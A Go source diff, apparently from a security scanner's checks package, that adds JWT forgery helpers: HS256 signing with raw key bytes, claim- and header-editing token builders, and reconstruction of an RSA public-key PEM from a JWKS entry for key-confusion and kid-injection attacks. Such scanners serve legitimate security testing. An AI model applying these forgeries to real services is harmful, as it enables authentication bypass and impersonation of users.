@@ -3,11 +3,15 @@ package checks
 import (
 	"bufio"
 	"crypto/hmac"
+	"crypto/rsa"
 	"crypto/sha256"
+	"crypto/x509"
 	_ "embed"
 	"encoding/base64"
 	"encoding/json"
+	"encoding/pem"
 	"errors"
+	"math/big"
 	"strings"
 )
 
@@ -217,10 +221,99 @@ func (t *jwt) forgeHS256Resign(secret string, edits map[string]any) (string, err
 // is the literal segment strings, never a re-marshalled header, so the output
 // is byte-for-byte reproducible.
 func signHS256(headerSeg, payloadSeg, secret string) string {
-	mac := hmac.New(sha256.New, []byte(secret))
+	return signHS256Bytes(headerSeg, payloadSeg, []byte(secret))
+}
+
+// signHS256Bytes is signHS256 over raw key bytes rather than a passphrase. Key
+// bytes (not a string secret) are what the key-confusion and kid-injection
+// forgeries sign with: an empty file read, the bytes of a static asset, or a
+// public-key PEM.
+func signHS256Bytes(headerSeg, payloadSeg string, key []byte) string {
+	mac := hmac.New(sha256.New, key)
 	mac.Write([]byte(headerSeg + "." + payloadSeg))
 	sig := b64urlEncode(mac.Sum(nil))
 	return headerSeg + "." + payloadSeg + "." + sig
+}
+
+// forgeHS256WithKey builds an HS256 token from the original claims (with edits
+// applied), signed with the raw key bytes. The header is a copy of the original
+// header with headerEdits applied and "alg" forced to HS256, so key-selection
+// material the verifier reads (a "kid") survives the algorithm switch and the
+// token still looks like the target's own. It is the shared builder of the
+// key-confusion forgery (header unchanged apart from alg, key = the public key)
+// and the kid-injection forgery (header carries the injected kid).
+func (t *jwt) forgeHS256WithKey(headerEdits, edits map[string]any, key []byte) (string, error) {
+	header := make(map[string]any, len(t.header)+len(headerEdits)+1)
+	for k, v := range t.header {
+		header[k] = v
+	}
+	for k, v := range headerEdits {
+		header[k] = v
+	}
+	header["alg"] = "HS256"
+	encHeader, err := json.Marshal(header)
+	if err != nil {
+		return "", err
+	}
+
+	payloadBytes, err := b64urlDecode(t.payloadSeg)
+	if err != nil {
+		return "", errors.New("jwt: payload is not valid base64url")
+	}
+	var payload map[string]any
+	if err := json.Unmarshal(payloadBytes, &payload); err != nil {
+		return "", errors.New("jwt: payload is not a JSON object")
+	}
+	for k, v := range edits {
+		payload[k] = v
+	}
+	encPayload, err := json.Marshal(payload)
+	if err != nil {
+		return "", err
+	}
+	return signHS256Bytes(b64urlEncode(encHeader), b64urlEncode(encPayload), key), nil
+}
+
+// isAsymmetricAlg reports whether alg names an asymmetric signature algorithm
+// (RS*, PS* or ES*). Only those verifiers hold a PUBLIC key, which is what makes
+// the HS256 key-confusion forgery possible; an HS256 token has no public key to
+// confuse it with.
+func isAsymmetricAlg(alg string) bool {
+	for _, prefix := range []string{"RS", "PS", "ES"} {
+		if strings.HasPrefix(alg, prefix) {
+			return true
+		}
+	}
+	return false
+}
+
+// rsaPublicKeyPEM rebuilds the PEM encoding (PKIX/SPKI DER in a "PUBLIC KEY"
+// block) of the RSA key described by the base64url JWK members n (modulus) and e
+// (exponent). Those are the exact bytes an RS256 verifier derives from a mined
+// JWKS entry, which is why the key-confusion forgery can use them as its HMAC
+// key: a verifier that mistakes its public key for a shared secret computes the
+// same HMAC over the same bytes.
+func rsaPublicKeyPEM(nB64, eB64 string) ([]byte, error) {
+	nRaw, err := b64urlDecode(nB64)
+	if err != nil {
+		return nil, errors.New("jwk: n is not valid base64url")
+	}
+	eRaw, err := b64urlDecode(eB64)
+	if err != nil {
+		return nil, errors.New("jwk: e is not valid base64url")
+	}
+	if len(nRaw) == 0 || len(eRaw) == 0 || len(eRaw) > 8 {
+		return nil, errors.New("jwk: n/e are not a usable RSA public key")
+	}
+	e := int(new(big.Int).SetBytes(eRaw).Int64())
+	if e < 3 {
+		return nil, errors.New("jwk: e is not a usable RSA exponent")
+	}
+	der, err := x509.MarshalPKIXPublicKey(&rsa.PublicKey{N: new(big.Int).SetBytes(nRaw), E: e})
+	if err != nil {
+		return nil, err
+	}
+	return pem.EncodeToMemory(&pem.Block{Type: "PUBLIC KEY", Bytes: der}), nil
 }
 
 // sigSegOf returns the signature (third) segment of a signed token.
